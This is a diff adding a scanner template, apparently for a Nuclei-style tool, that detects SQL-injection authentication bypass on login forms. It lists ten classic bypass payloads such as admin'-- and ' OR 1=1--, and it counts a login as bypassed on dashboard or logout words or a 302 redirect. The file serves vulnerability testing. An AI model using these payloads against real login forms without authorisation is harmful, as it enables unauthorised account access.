@@ -1,0 +1,42 @@
+id: sqli-login-bypass
+
+info:
+  name: 'SQL Injection — Authentication Bypass'
+  severity: 'critical'
+  description: |
+    로그인 폼에서 SQL 인젝션으로 인증을 우회하는 취약점 탐지.
+    admin'-- 등의 페이로드로 패스워드 검증 쿼리 자체를 무력화.
+
+definition:
+  method: ['POST']
+  position: ['body', 'form_field']
+
+payloads:
+  - "admin'--"
+  - "admin' #"
+  - "admin'/*"
+  - "' OR 1=1--"
+  - "' OR '1'='1'--"
+  - "admin' OR '1'='1'--"
+  - "') OR ('1'='1"
+  - "admin') OR ('1'='1'--"
+  - "' OR 1=1#"
+  - "\" OR \"1\"=\"1"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'dashboard'
+      - 'welcome'
+      - 'logout'
+      - 'admin panel'
+      - '로그아웃'
+      - '대시보드'
+      - '마이페이지'
+      - 'my account'
+
+  - type: status
+    status:
+      - 302             # 로그인 성공 후 리다이렉트
